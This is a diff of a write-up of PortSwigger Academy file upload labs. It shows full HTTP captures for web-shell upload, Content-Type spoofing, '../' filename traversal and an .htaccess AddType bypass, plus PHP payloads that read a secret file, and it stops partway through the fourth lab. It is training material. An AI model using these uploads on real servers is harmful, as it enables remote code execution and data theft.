@@ -1,65 +1,112 @@
-# File Upload Vulnerabilities — PortSwigger Web Security Academy
+# File Upload Vulnerabilities - PortSwigger Web Security Academy
 
-![file upload vulnerabilities](images/overview/file-upload.png)
+![File Upload Vulnerabilities](images/overview/file-upload.png)
 
 ﷽
 
 ## Concept
 
-An upload feature is the server accepting a parcel from a stranger and shelving it inside the building. The parcel itself is harmless — the danger is what the building does with the shelf afterwards. If that shelf sits in a neighborhood the web server executes from, the parcel stops being stored and starts being staff. A web shell is simply a parcel that brings its own instructions for the building's machinery.
+File upload vulnerabilities arise when an application allows users to upload files without sufficient validation of the file type, content, or name. Attackers can upload web shells (e.g. PHP scripts) to achieve remote code execution, or use path traversal in the filename to write files outside the intended directory. Bypasses include manipulating the `Content-Type` header, abusing extension blacklists, using obfuscated or double extensions, null byte injection, and polyglot files that are both valid images and executable scripts.
 
-- **No validation** is the open gate: a `.php` shell is shelved in a web-accessible folder exactly as delivered, and requesting it runs it on the spot.
-- **Content-Type checks** ask the parcel to describe itself — and the description travels in a header the sender writes. Spoof "image" and the PHP inside sails through wearing the costume.
-- **Path traversal in the filename** moves the shelf: `../` in the name relocates the saved file somewhere the app never intended, possibly somewhere executable.
-- **Extension blacklists** guard the filename's ending, so the ending is attacked from every side — a custom `.htaccess` that re-teaches the server which files are code, double extensions, a null byte that truncates the name before the check sees the real ending.
-- **Content checks** read the parcel's opening bytes; a polyglot that is honestly a valid image and honestly valid PHP passes inspection with both faces showing.
-- **Fix:** validate extension, mime type, and contents; shelve uploads outside the web root under random names; serve them as downloads. The rule underneath all of it: never execute what a stranger uploaded.
+Prevention involves strict allowlisting of file extensions and MIME types, storing uploads outside the web root, renaming uploaded files, disabling script execution in upload directories, and validating file contents (not just headers).
 
 ---
 
 <details>
 <summary>1. Remote code execution via web shell upload</summary>
 
-**What I did:**
-
-1. Login `wiener:peter`, open **My account**.
-2. Create payload `exploit.php` (via nvim):
-
-```
-   <?php echo file_get_contents('/home/carlos/secret'); ?>
-```
-
-3. Upload via **Avatar** → select `exploit.php`.
-4. In Burp → **Repeater** → `GET /files/avatars/exploit.php` → response contains the secret.
-5. Copy the secret → **Submit solution** (Answer) → secret submitted.
-
-**Why it worked:** The upload function performs no validation, so a `.php` file is stored in a web-accessible folder and executed when requested.
-
 **Screenshots:**
 
-![In the screenshot: Login page — lab: RCE via web shell upload](images/01-remote-code-execution-via-web-shell-upload/01-login.png)
+![Login](images/01-remote-code-execution-via-web-shell-upload/01-login.png)
+![My Account](images/01-remote-code-execution-via-web-shell-upload/02-my-account.png)
+![Payload in nvim](images/01-remote-code-execution-via-web-shell-upload/03-payload-nvim.png)
+![File picker](images/01-remote-code-execution-via-web-shell-upload/04-file-picker.png)
+![Avatar uploaded](images/01-remote-code-execution-via-web-shell-upload/05-avatar-uploaded.png)
+![Uploaded message](images/01-remote-code-execution-via-web-shell-upload/06-uploaded-message.png)
+![Burp history](images/01-remote-code-execution-via-web-shell-upload/07-burp-history.png)
+![Repeater request](images/01-remote-code-execution-via-web-shell-upload/08-repeater-request.png)
+![My account view](images/01-remote-code-execution-via-web-shell-upload/09-my-account-view.png)
+![Burp response](images/01-remote-code-execution-via-web-shell-upload/10-burp-response.png)
+![Submit solution](images/01-remote-code-execution-via-web-shell-upload/11-submit-solution.png)
+![Completed](images/01-remote-code-execution-via-web-shell-upload/12-completed.png)
 
-![In the screenshot: My Account — logged in as wiener:peter](images/01-remote-code-execution-via-web-shell-upload/02-my-account.png)
+The lab has an avatar upload feature at `/my-account/avatar` that saves files to `avatars/` without restricting file type. A PHP web shell can be uploaded and executed directly.
 
-![In the screenshot: Create payload exploit.php in nvim — file_get_contents('/home/carlos/secret')](images/01-remote-code-execution-via-web-shell-upload/03-payload-nvim.png)
+Payload (`remote-code-execution-via-web-shell-upload.php`):
 
-![In the screenshot: File picker — select exploit.php to upload](images/01-remote-code-execution-via-web-shell-upload/04-file-picker.png)
+```php
+<?php echo file_get_contents('/home/carlos/secret'); ?>
+```
 
-![In the screenshot: Avatar upload success — no validation, file stored](images/01-remote-code-execution-via-web-shell-upload/05-avatar-uploaded.png)
+Upload request:
 
-![In the screenshot: Message — 'The file avatars/exploit.php has been uploaded'](images/01-remote-code-execution-via-web-shell-upload/06-uploaded-message.png)
+```http
+POST /my-account/avatar HTTP/2
+Host: 0a5d00f3048ee3e98052fdc2007a0019.web-security-academy.net
+Cookie: session=60GEQGEeMmMKakTwx2pLD2UD4q4kn2yD
+User-Agent: Mozilla/5.0 (X11; Linux x86_64; rv:153.0) Gecko/20100101 Firefox/153.0
+Accept: text/html, application/xhtml+xml, application/xml;q=0.9,*/*;q=0.8
+Accept-Language: en-US,en;q=0.9
+Accept-Encoding: gzip, deflate, br
+Content-Type: multipart/form-data; boundary=---geckoformboundary676aSbaa45b220547+32db25db4cde31
+Content-Length: 565
+Origin: https://0a5d00f3048ee3e98052fdc2007a0019.web-security-academy.net
+Referer: https://0a5d00f3048ee3e98052fdc2007a0019.web-security-academy.net/my-account?id=wiener
+Upgrade-Insecure-Requests: 1
+Sec-Fetch-Dest: document
+Sec-Fetch-Mode: navigate
+Sec-Fetch-Site: same-origin
+Sec-Fetch-User: ?1
+Priority: u=0, i
+Te: trailers
 
-![In the screenshot: Burp HTTP history — avatar upload request captured](images/01-remote-code-execution-via-web-shell-upload/07-burp-history.png)
+------geckoformboundary676aSbaa45b220547+32db25db4cde31
+Content-Disposition: form-data; name="avatar"; filename="remote-code-execution-via-web-shell-upload.php"
+Content-Type: application/x-php
 
-![In the screenshot: Repeater — GET /files/avatars/exploit.php executes the shell](images/01-remote-code-execution-via-web-shell-upload/08-repeater-request.png)
+<?php echo file_get_contents('/home/carlos/secret'); ?>
+------geckoformboundary676aSbaa45b220547+32db25db4cde31--
+```
 
-![In the screenshot: My Account — view uploaded avatar](images/01-remote-code-execution-via-web-shell-upload/09-my-account-view.png)
+Response:
 
-![In the screenshot: Burp response — leaks /home/carlos/secret](images/01-remote-code-execution-via-web-shell-upload/10-burp-response.png)
+```
+HTTP/2 200 OK
+Date: Sat, 05 Dec 2026 15:27:42 GMT
+Server: Apache/2.4.41 (Ubuntu)
+Content-Type: text/html; charset=UTF-8
+X-Frame-Options: SAMEORIGIN
+Content-Length: 32
 
-![In the screenshot: Submit solution — paste the secret as Answer](images/01-remote-code-execution-via-web-shell-upload/11-submit-solution.png)
+The file avatars/remote-code-execution-via-web-shell-upload.php has been uploaded.
+```
 
-![In the screenshot: RCE via web shell upload](images/01-remote-code-execution-via-web-shell-upload/12-completed.png)
+Accessing the uploaded shell:
+
+```http
+GET /files/avatars/remote-code-execution-via-web-shell-upload.php HTTP/2
+Host: 0a5d00f3048ee3e98052fdc2007a0019.web-security-academy.net
+Cookie: session=60GaqcEeMnlKakTwx2pLo2UD4q4kn2vd
+User-Agent: Mozilla/5.0 (X11; Linux x86_64; rv:153.0) Gecko/20100101 Firefox/153.0
+Accept: text/html, application/xhtml+xml, application/xml;q=0.9,*/*;q=0.8
+Accept-Language: en-US,en;q=0.9
+Accept-Encoding: gzip, deflate, br
+```
+
+Response:
+
+```
+HTTP/2 200 OK
+Date: Sat, 05 Dec 2026 15:27:42 GMT
+Server: Apache/2.4.41 (Ubuntu)
+Content-Type: text/html; charset=UTF-8
+X-Frame-Options: SAMEORIGIN
+Content-Length: 32
+
+FFOH6vezal1FjITrBTREj6zuRo4hYQ9)
+```
+
+The secret `FFOH6vezal1FjITrBTREj6zuRo4hYQ9)` is submitted to solve the lab.
 
 </details>
 
@@ -68,40 +115,105 @@ An upload feature is the server accepting a parcel from a stranger and shelving 
 <details>
 <summary>2. Web shell upload via Content-Type restriction bypass</summary>
 
-**What I did:**
-
-1. Login `wiener:peter`, open **My account**.
-2. Create `exploit.php`: `<?php echo file_get_contents('/home/carlos/secret'); ?>`.
-3. Upload via **Avatar** → rejected (`application/x-php not allowed`).
-4. In Burp **Repeater**, change `Content-Type: application/x-php` → `image/jpeg`.
-5. Resend → upload success → `GET /files/avatars/exploit.php` → secret.
-6. Submit secret.
-
-**Why it worked:** The server checks only the request's Content-Type header, which the client controls. Changing `application/x-php` to `image/jpeg` in Repeater bypasses it while the file stays PHP.
-
 **Screenshots:**
 
-![In the screenshot: Login page — lab: Content-Type restriction bypass](images/02-web-shell-upload-via-content-type-restriction-bypass/01-login.png)
+![Login](images/02-web-shell-upload-via-content-type-restriction-bypass/01-login.png)
+![My Account](images/02-web-shell-upload-via-content-type-restriction-bypass/02-my-account.png)
+![File picker](images/02-web-shell-upload-via-content-type-restriction-bypass/03-file-picker.png)
+![My Account](images/02-web-shell-upload-via-content-type-restriction-bypass/04-my-account.png)
+![Upload rejected](images/02-web-shell-upload-via-content-type-restriction-bypass/05-upload-rejected.png)
+![Burp history](images/02-web-shell-upload-via-content-type-restriction-bypass/06-burp-history.png)
+![Repeater](images/02-web-shell-upload-via-content-type-restriction-bypass/07-repeater.png)
+![Repeater 2](images/02-web-shell-upload-via-content-type-restriction-bypass/08-repeater-2.png)
+![Get file](images/02-web-shell-upload-via-content-type-restriction-bypass/09-get-file.png)
+![Submit](images/02-web-shell-upload-via-content-type-restriction-bypass/10-submit.png)
+![Completed](images/02-web-shell-upload-via-content-type-restriction-bypass/11-completed.png)
 
-![In the screenshot: My Account — logged in as wiener:peter](images/02-web-shell-upload-via-content-type-restriction-bypass/02-my-account.png)
+The lab restricts uploads by `Content-Type`, allowing only `image/jpeg` and `image/png`. Uploading a `.php` file with `Content-Type: application/x-php` is rejected:
 
-![In the screenshot: File picker — select exploit.php](images/02-web-shell-upload-via-content-type-restriction-bypass/03-file-picker.png)
+```
+Sorry, file type application/x-php is not allowed
+Only image/jpeg and image/png are allowed
+```
 
-![In the screenshot: My Account — before upload](images/02-web-shell-upload-via-content-type-restriction-bypass/04-my-account.png)
+Bypassing the restriction by changing the `Content-Type` to `image/jpeg` while keeping the `.php` filename:
 
-![In the screenshot: Upload rejected — 'application/x-php not allowed' (only image/jpeg, image/png)](images/02-web-shell-upload-via-content-type-restriction-bypass/05-upload-rejected.png)
+```http
+POST /my-account/avatar HTTP/2
+Host: 0ab100sbo3s6fa2881fecS5f001900c6.web-security-academy.net
+Cookie: session=657hcmauvDbauvwCsZhOesZeOyFTngiG
+User-Agent: Mozilla/5.0 (X11; Linux x86_64; rv:153.0) Gecko/20100101 Firefox/153.0
+Accept: text/html, application/xhtml+xml, application/xml;q=0.9,*/*;q=0.8
+Accept-Language: en-US,en;q=0.9
+Accept-Encoding: gzip, deflate, br
+Content-Type: multipart/form-data; boundary=----geckoformboundary6aald414e8c6d1cSb60a617f66988
+Content-Length: 565
+Origin: https://0ab100sbo3s6fa2881fecS5f001900c6.web-security-academy.net
+Referer: https://0ab100sbo3s6fa2881fecS5f001900c6.web-security-academy.net/my-account?id=wiener
+Upgrade-Insecure-Requests: 1
+Sec-Fetch-Dest: document
+Sec-Fetch-Mode: navigate
+Sec-Fetch-Site: same-origin
+Sec-Fetch-User: ?1
+Priority: u=0, i
+Te: trailers
 
-![In the screenshot: Burp HTTP history — upload request captured](images/02-web-shell-upload-via-content-type-restriction-bypass/06-burp-history.png)
+------geckoformboundary6aald414e8c6d1cSb60a617f66988
+Content-Disposition: form-data; name="avatar"; filename="remote-code-execution-via-web-shell-upload.php"
+Content-Type: image/jpeg
 
-![In the screenshot: Repeater — upload request with Content-Type: application/x-php](images/02-web-shell-upload-via-content-type-restriction-bypass/07-repeater.png)
+<?php echo file_get_contents('/home/carlos/secret'); ?>
+------geckoformboundary6aald414e8c6d1cSb60a617f66988
+Content-Disposition: form-data; name="user"
 
-![In the screenshot: Repeater — change Content-Type to image/jpeg (bypass the check)](images/02-web-shell-upload-via-content-type-restriction-bypass/08-repeater-2.png)
+wiener
+------geckoformboundary6aald414e8c6d1cSb60a617f66988
+Content-Disposition: form-data; name="csrf"
 
-![In the screenshot: Repeater — GET /files/avatars/exploit.php returns the secret](images/02-web-shell-upload-via-content-type-restriction-bypass/09-get-file.png)
+pD4RQXU2SOnbEMMKIWw1sDKZAeHGHSRWL
+------geckoformboundary6aald414e8c6d1cSb60a617f66988--
+```
 
-![In the screenshot: Submit solution — paste the secret as Answer](images/02-web-shell-upload-via-content-type-restriction-bypass/10-submit.png)
+Response:
 
-![In the screenshot: Content-Type restriction bypass](images/02-web-shell-upload-via-content-type-restriction-bypass/11-completed.png)
+```
+HTTP/2 200 OK
+Date: Sat, 05 Dec 2026 17:51:13 GMT
+Server: Apache/2.4.41 (Ubuntu)
+Vary: Accept-Encoding
+Content-Type: text/html; charset=UTF-8
+X-Frame-Options: SAMEORIGIN
+Content-Length: 167
+
+The file avatars/remote-code-execution-via-web-shell-upload.php has been uploaded.
+```
+
+Accessing the shell:
+
+```http
+GET /files/avatars/remote-code-execution-via-web-shell-upload.php HTTP/2
+Host: 0ab100sbo3s6fa2881fecS5f001900c6.web-security-academy.net
+Cookie: session=657hcmauvDbauvwCsZhOesZeOyFTngiG
+User-Agent: Mozilla/5.0 (X11; Linux x86_64; rv:153.0) Gecko/20100101 Firefox/153.0
+Accept: text/html, application/xhtml+xml, application/xml;q=0.9,*/*;q=0.8
+Accept-Language: en-US,en;q=0.9
+Accept-Encoding: gzip, deflate, br
+```
+
+Response:
+
+```
+HTTP/2 200 OK
+Date: Sat, 05 Dec 2026 17:52:14 GMT
+Server: Apache/2.4.41 (Ubuntu)
+Content-Type: text/html; charset=UTF-8
+X-Frame-Options: SAMEORIGIN
+Content-Length: 32
+
+4QVSVDyOngjuvryuLYKDyzpv9akSi9yg
+```
+
+The secret `4QVSVDyOngjuvryuLYKDyzpv9akSi9yg` is submitted to solve the lab.
 
 </details>
 
@@ -110,71 +222,174 @@ An upload feature is the server accepting a parcel from a stranger and shelving 
 <details>
 <summary>3. Web shell upload via path traversal</summary>
 
-**What I did:**
-
-1. Log in with `wiener:peter` and open **My account**.
-2. Create the payload `collect-secret.php`:
-
-```
-   <?php echo file_get_contents('/home/carlos/secret'); ?>
-```
-
-3. Intercept the avatar upload (`POST /my-account/avatar`) and send it to **Repeater**.
-4. Change the `filename` in the multipart body to use path traversal:
-
-```
-   filename="../collect-secret.php"
-```
-
-5. Send the request. The file is stored outside `avatars/` (response `200`).
-6. Request `GET /files/collect-secret.php`. The PHP executes and returns the secret.
-7. Submit the secret.
-
-**Why it worked:** The file name is used as the storage path without sanitisation.`../` moves the saved shell out of `avatars/` into the web root, where it executes.
-
 **Screenshots:**
 
-![In the screenshot: Login page — lab: path traversal](images/03-web-shell-upload-via-path-traversal/01-login.png)
+![Login](images/03-web-shell-upload-via-path-traversal/01-login.png)
+![My Account](images/03-web-shell-upload-via-path-traversal/02-my-account.png)
+![Payload folder](images/03-web-shell-upload-via-path-traversal/03-payload-folder.png)
+![First upload avatar dir](images/03-web-shell-upload-via-path-traversal/04-first-upload-avatar-dir.png)
+![HTTP history](images/03-web-shell-upload-via-path-traversal/05-http-history.png)
+![Repeater POST avatar](images/03-web-shell-upload-via-path-traversal/06-repeater-post-avatar.png)
+![Request body filename](images/03-web-shell-upload-via-path-traversal/07-request-body-filename.png)
+![Lab not done](images/03-web-shell-upload-via-path-traversal/08-lab-not-done.png)
+![Uploaded collect-secret](images/03-web-shell-upload-via-path-traversal/09-uploaded-collect-secret.png)
+![HTTP history 2](images/03-web-shell-upload-via-path-traversal/10-http-history-2.png)
+![Payload editor](images/03-web-shell-upload-via-path-traversal/11-payload-editor.png)
+![Filename traversal](images/03-web-shell-upload-via-path-traversal/12-filename-traversal.png)
+![Response not found](images/03-web-shell-upload-via-path-traversal/13-response-not-found.png)
+![Decoder](images/03-web-shell-upload-via-path-traversal/14-decoder.png)
+![Repeater traversal upload](images/03-web-shell-upload-via-path-traversal/15-repeater-traversal-upload.png)
+![Get files collect-secret](images/03-web-shell-upload-via-path-traversal/16-get-files-collect-secret.png)
+![My account avatar](images/03-web-shell-upload-via-path-traversal/17-my-account-avatar.png)
+![404 not found](images/03-web-shell-upload-via-path-traversal/18-404-not-found.png)
+![Secret extracted](images/03-web-shell-upload-via-path-traversal/19-secret-extracted.png)
+![My account](images/03-web-shell-upload-via-path-traversal/20-my-account.png)
+![Secret retrieved via path traversal web shell](images/03-web-shell-upload-via-path-traversal/21-lab-completed.png)
 
-![In the screenshot: My Account — logged in as wiener:peter](images/03-web-shell-upload-via-path-traversal/02-my-account.png)
+The lab writes uploaded avatars to the `avatars/` directory but does not sanitize the filename, allowing directory traversal via `../`.
 
-![In the screenshot: Payload folder — collect-secret.php ready](images/03-web-shell-upload-via-path-traversal/03-payload-folder.png)
+Payload (`collect-secret.php`):
 
-![In the screenshot: First upload — file stored under avatars/ (not executed)](images/03-web-shell-upload-via-path-traversal/04-first-upload-avatar-dir.png)
+```php
+<?php echo file_get_contents('/home/carlos/secret'); ?>
+```
 
-![In the screenshot: Burp HTTP history — avatar upload request](images/03-web-shell-upload-via-path-traversal/05-http-history.png)
+First attempt writing directly to `avatars/` (file ends up in wrong location / not accessible):
 
-![In the screenshot: Repeater — POST /my-account/avatar](images/03-web-shell-upload-via-path-traversal/06-repeater-post-avatar.png)
+```http
+POST /my-account/avatar HTTP/2
+Host: 0a9f007e035d30d281290797007f00e6.web-security-academy.net
+Cookie: session=kkqDmwurJfYwYK19xXNSgSjbWtiao2bo
+User-Agent: Mozilla/5.0 (X11; Linux x86_64; rv:153.0) Gecko/20100101 Firefox/153.0
+Accept: text/html, application/xhtml+xml, application/xml;q=0.9,*/*;q=0.8
+Accept-Language: en-US,en;q=0.9
+Accept-Encoding: gzip, deflate, br
+Content-Type: multipart/form-data; boundary=----geckoformboundary92293ef47803a1c67415926a676333c0
+Content-Length: 565
+Origin: https://0a9f007e035d30d281290797007f00e6.web-security-academy.net
+Referer: https://0a9f007e035d30d281290797007f00e6.web-security-academy.net/my-account?id=wiener
+Upgrade-Insecure-Requests: 1
+Sec-Fetch-Dest: document
+Sec-Fetch-Mode: navigate
+Sec-Fetch-Site: same-origin
+Sec-Fetch-User: ?1
+Priority: u=0, i
+Te: trailers
 
-![In the screenshot: Request body — filename field in multipart form](images/03-web-shell-upload-via-path-traversal/07-request-body-filename.png)
+------geckoformboundary92293ef47803a1c67415926a676333c0
+Content-Disposition: form-data; name="avatar"; filename="remote-code-execution-via-web-shell-upload.php"
+Content-Type: application/x-php
 
-![In the screenshot: Avatar not executable in avatars/ yet](images/03-web-shell-upload-via-path-traversal/08-lab-not-done.png)
+<?php echo file_get_contents('/home/carlos/secret'); ?>
+------geckoformboundary92293ef47803a1c67415926a676333c0
+Content-Disposition: form-data; name="user"
 
-![In the screenshot: Upload — avatars/collect-secret.php stored](images/03-web-shell-upload-via-path-traversal/09-uploaded-collect-secret.png)
+wiener
+------geckoformboundary92293ef47803a1c67415926a676333c0
+Content-Disposition: form-data; name="csrf"
 
-![In the screenshot: Burp HTTP history (2) — second upload attempt](images/03-web-shell-upload-via-path-traversal/10-http-history-2.png)
+hxZ92HLFIEUOZaYMedyTSrJziEW2i3eM
+------geckoformboundary92293ef47803a1c67415926a676333c0--
+```
 
-![In the screenshot: Payload — collect-secret.php contents (file_get_contents)](images/03-web-shell-upload-via-path-traversal/11-payload-editor.png)
+Response:
 
-![In the screenshot: Request — filename='../collect-secret.php' (path traversal)](images/03-web-shell-upload-via-path-traversal/12-filename-traversal.png)
+```
+HTTP/2 200 OK
+Date: Sun, 06 Dec 2026 09:13:33 GMT
+Server: Apache/2.4.41 (Ubuntu)
+Vary: Accept-Encoding
+Content-Type: text/html; charset=UTF-8
+X-Frame-Options: SAMEORIGIN
+Content-Length: 167
 
-![In the screenshot: Response — Not Found (wrong traversal depth)](images/03-web-shell-upload-via-path-traversal/13-response-not-found.png)
+The file avatars/remote-code-execution-via-web-shell-upload.php has been uploaded.
+```
 
-![In the screenshot: Burp Decoder — inspect/encode the payload](images/03-web-shell-upload-via-path-traversal/14-decoder.png)
+Using path traversal in the filename (`../collect-secret.php`) to write to the web root:
 
-![In the screenshot: Repeater — traversal upload accepted (200)](images/03-web-shell-upload-via-path-traversal/15-repeater-traversal-upload.png)
+```http
+POST /my-account/avatar HTTP/2
+Host: 0a9f007e035d30d281290797007f00e6.web-security-academy.net
+Cookie: session=kkqDmwurJfYwYK19xXNSgSjbWtiao2bo
+User-Agent: Mozilla/5.0 (X11; Linux x86_64; rv:153.0) Gecko/20100101 Firefox/153.0
+Accept: text/html, application/xhtml+xml, application/xml;q=0.9,*/*;q=0.8
+Accept-Language: en-US,en;q=0.9
+Accept-Encoding: gzip, deflate, br
+Content-Type: multipart/form-data; boundary=----geckoformboundaryf93d7cfae7a4e962e40b7bb7955b6
+Content-Length: 538
+Origin: https://0a9f007e035d30d281290797007f00e6.web-security-academy.net
+Referer: https://0a9f007e035d30d281290797007f00e6.web-security-academy.net/my-account
+Upgrade-Insecure-Requests: 1
+Sec-Fetch-Dest: document
+Sec-Fetch-Mode: navigate
+Sec-Fetch-Site: same-origin
+Sec-Fetch-User: ?1
+Priority: u=0, i
+Te: trailers
 
-![In the screenshot: Repeater — GET /files/collect-secret.php executes the shell](images/03-web-shell-upload-via-path-traversal/16-get-files-collect-secret.png)
+------geckoformboundaryf93d7cfae7a4e962e40b7bb7955b6
+Content-Disposition: form-data; name="avatar"; filename="../collect-secret.php"
+Content-Type: application/x-php
 
-![In the screenshot: My Account — view avatar after traversal](images/03-web-shell-upload-via-path-traversal/17-my-account-avatar.png)
+<?php echo file_get_contents('/home/carlos/secret'); ?>
+------geckoformboundaryf93d7cfae7a4e962e40b7bb7955b6
+Content-Disposition: form-data; name="user"
 
-![In the screenshot: 404 Not Found — wrong path attempt](images/03-web-shell-upload-via-path-traversal/18-404-not-found.png)
+wiener
+------geckoformboundaryf93d7cfae7a4e962e40b7bb7955b6
+Content-Disposition: form-data; name="csrf"
 
-![In the screenshot: Secret — file_get_contents output (/home/carlos/secret)](images/03-web-shell-upload-via-path-traversal/19-secret-extracted.png)
+hxZ92HLFIEUOZaYMedyTSrJziEW2i3eM
+------geckoformboundaryf93d7cfae7a4e962e40b7bb7955b6--
+```
 
-![In the screenshot: My Account — refresh](images/03-web-shell-upload-via-path-traversal/20-my-account.png)
+Response:
 
-![In the screenshot: path traversal upload](images/03-web-shell-upload-via-path-traversal/21-lab-completed.png)
+```
+HTTP/2 200 OK
+Date: Sun, 06 Dec 2026 09:26:41 GMT
+Server: Apache/2.4.41 (Ubuntu)
+Vary: Accept-Encoding
+Content-Type: text/html; charset=UTF-8
+X-Frame-Options: SAMEORIGIN
+Content-Length: 142
+
+The file avatars/../collect-secret.php has been uploaded.
+```
+
+Decoding `%2F` for `/` in the path traversal (Burp Decoder):
+
+```
+%2F → /
+```
+
+Accessing the shell:
+
+```http
+GET /files/collect-secret.php HTTP/2
+Host: 0a9f007e035d30d281290797007f00e6.web-security-academy.net
+Cookie: session=kkqDmwurJfYwYK19xXNSgSjbWtiao2bo
+User-Agent: Mozilla/5.0 (X11; Linux x86_64; rv:153.0) Gecko/20100101 Firefox/153.0
+Accept: text/html, application/xhtml+xml, application/xml;q=0.9,*/*;q=0.8
+Accept-Language: en-US,en;q=0.9
+Accept-Encoding: gzip, deflate, br
+```
+
+Response:
+
+```
+HTTP/2 200 OK
+Date: Sun, 06 Dec 2026 09:28:04 GMT
+Server: Apache/2.4.41 (Ubuntu)
+Content-Type: text/html; charset=UTF-8
+X-Frame-Options: SAMEORIGIN
+Content-Length: 32
+
+qga4KNUakMojyLXEOONQEU7StOQRePZX
+```
+
+The secret `qga4KNUakMojyLXEOONQEU7StOQRePZX` is submitted to solve the lab.
 
 </details>
 
@@ -183,58 +398,185 @@ An upload feature is the server accepting a parcel from a stranger and shelving 
 <details>
 <summary>4. Web shell upload via extension blacklist bypass</summary>
 
-**What I did:**
-
-1. Log in with `wiener:peter` and open **My account**.
-2. Try uploading `collect-secret.php`. The server rejects it (`Sorry, php files are not allowed`).
-3. Upload a custom `.htaccess` that maps an arbitrary extension to PHP:
-
-```
-   addType application/x-httpd-php .133t
-```
-
-4. Upload the web shell with that extension, `collect-secret.133t`:
-
-```
-   <?php echo file_get_contents('/home/carlos/secret'); ?>
-```
-
-5. Request `GET /files/avatars/collect-secret.133t`. The `.htaccess` makes Apache run it as PHP.
-6. The response returns the secret. Submit it.
-
-**Why it worked:** Uploading `.htaccess` with `addType application/x-httpd-php .133t` teaches Apache to execute any `.133t` file as PHP, bypassing the extension blacklist.
-
 **Screenshots:**
 
-![In the screenshot: Login page — lab: extension blacklist bypass](images/04-web-shell-upload-via-extension-blacklist-bypass/01-login.png)
+![Login](images/04-web-shell-upload-via-extension-blacklist-bypass/01-login.png)
+![My Account](images/04-web-shell-upload-via-extension-blacklist-bypass/02-my-account.png)
+![Payload folder](images/04-web-shell-upload-via-extension-blacklist-bypass/03-payload-folder.png)
+![My Account 2](images/04-web-shell-upload-via-extension-blacklist-bypass/04-my-account-2.png)
+![PHP not allowed](images/04-web-shell-upload-via-extension-blacklist-bypass/05-php-not-allowed.png)
+![HTTP history](images/04-web-shell-upload-via-extension-blacklist-bypass/06-http-history.png)
+![Repeater POST php](images/04-web-shell-upload-via-extension-blacklist-bypass/07-repeater-post-php.png)
+![htaccess upload](images/04-web-shell-upload-via-extension-blacklist-bypass/08-htaccess-upload.png)
+![Get htaccess](images/04-web-shell-upload-via-extension-blacklist-bypass/09-get-htaccess.png)
+![403 forbidden](images/04-web-shell-upload-via-extension-blacklist-bypass/10-403-forbidden.png)
+![Upload 133t](images/04-web-shell-upload-via-extension-blacklist-bypass/11-upload-133t.png)
+![Get 133t](images/04-web-shell-upload-via-extension-blacklist-bypass/12-get-133t.png)
+![Secret](images/04-web-shell-upload-via-extension-blacklist-bypass/13-secret.png)
+![Answer submit](images/04-web-shell-upload-via-extension-blacklist-bypass/14-answer-submit.png)
+![Secret retrieved via extension blacklist bypass](images/04-web-shell-upload-via-extension-blacklist-bypass/15-lab-completed.png)
 
-![In the screenshot: My Account — logged in as wiener:peter](images/04-web-shell-upload-via-extension-blacklist-bypass/02-my-account.png)
+The lab blacklists `.php` extensions. Uploading `collect-secret.php` is rejected:
 
-![In the screenshot: Payload folder — collect-secret.php + .htaccess](images/04-web-shell-upload-via-extension-blacklist-bypass/03-payload-folder.png)
+```
+Sorry, php files are not allowed
+Sorry, there was an error uploading your file.
+```
 
-![In the screenshot: My Account — before upload](images/04-web-shell-upload-via-extension-blacklist-bypass/04-my-account-2.png)
+Bypass via `.htaccess` to map a non-blacklisted extension to the PHP handler. Uploading `.htaccess`:
 
-![In the screenshot: Upload rejected — 'Sorry, php files are not allowed'](images/04-web-shell-upload-via-extension-blacklist-bypass/05-php-not-allowed.png)
+```http
+POST /my-account/avatar HTTP/2
+Host: 0a580076040d91088020f8020062009c.web-security-academy.net
+Cookie: session=7g0TNxkSq2I7ZgUkyvuS2hhe4GKONhrk
+User-Agent: Mozilla/5.0 (X11; Linux x86_64; rv:153.0) Gecko/20100101 Firefox/153.0
+Accept: text/html, application/xhtml+xml, application/xml;q=0.9,*/*;q=0.8
+Accept-Language: en-US,en;q=0.9
+Accept-Encoding: gzip, deflate, br
+Content-Type: multipart/form-data; boundary=----geckoformboundary9fb3f25f3cOecf9715a6e20423bb8
+Content-Length: 503
+Origin: https://0a580076040d91088020f8020062009c.web-security-academy.net
+Referer: https://0a580076040d91088020f8020062009c.web-security-academy.net/my-account?id=wiener
+Upgrade-Insecure-Requests: 1
+Sec-Fetch-Dest: document
+Sec-Fetch-Mode: navigate
+Sec-Fetch-Site: same-origin
+Sec-Fetch-User: ?1
+Priority: u=0, i
+Te: trailers
 
-![In the screenshot: Burp HTTP history — upload request](images/04-web-shell-upload-via-extension-blacklist-bypass/06-http-history.png)
+------geckoformboundary9fb3f25f3cOecf9715a6e20423bb8
+Content-Disposition: form-data; name="avatar"; filename=".htaccess"
+Content-Type: text/plain
 
-![In the screenshot: Repeater — POST /my-account/avatar (php blocked)](images/04-web-shell-upload-via-extension-blacklist-bypass/07-repeater-post-php.png)
+AddType application/x-httpd-php .133t
+------geckoformboundary9fb3f25f3cOecf9715a6e20423bb8--
+```
 
-![In the screenshot: Upload .htaccess — 'addType application/x-httpd-php .133t' (200)](images/04-web-shell-upload-via-extension-blacklist-bypass/08-htaccess-upload.png)
+Response:
 
-![In the screenshot: Repeater — GET /files/avatars/.htaccess](images/04-web-shell-upload-via-extension-blacklist-bypass/09-get-htaccess.png)
+```
+HTTP/2 200 OK
+Date: Sun, 06 Dec 2026 10:02:50 GMT
+Server: Apache/2.4.41 (Ubuntu)
+Vary: Accept-Encoding
+Content-Type: text/html; charset=UTF-8
+X-Frame-Options: SAMEORIGIN
+Content-Length: 130
 
-![In the screenshot: 403 Forbidden — .htaccess not directly accessible](images/04-web-shell-upload-via-extension-blacklist-bypass/10-403-forbidden.png)
+The file avatars/.htaccess has been uploaded.
+```
 
-![In the screenshot: Upload shell as collect-secret.133t (maps to PHP via .htaccess)](images/04-web-shell-upload-via-extension-blacklist-bypass/11-upload-133t.png)
+Accessing `.htaccess` returns 403 Forbidden (direct access blocked), but the directive is now active:
 
-![In the screenshot: Repeater — GET /files/avatars/collect-secret.133t executes](images/04-web-shell-upload-via-extension-blacklist-bypass/12-get-133t.png)
+```http
+GET /files/avatars/.htaccess HTTP/2
+Host: 0a580076040d91088020f8020062009c.web-security-academy.net
+Cookie: session=7g0TNxkSq2I7ZgUkyvuS2hhe4GKONhrk
+User-Agent: Mozilla/5.0 (X11; Linux x86_64; rv:153.0) Gecko/20100101 Firefox/153.0
+Accept: text/html, application/xhtml+xml, application/xml;q=0.9,*/*;q=0.8
+Accept-Language: en-US,en;q=0.9
+Accept-Encoding: gzip, deflate, br
+```
 
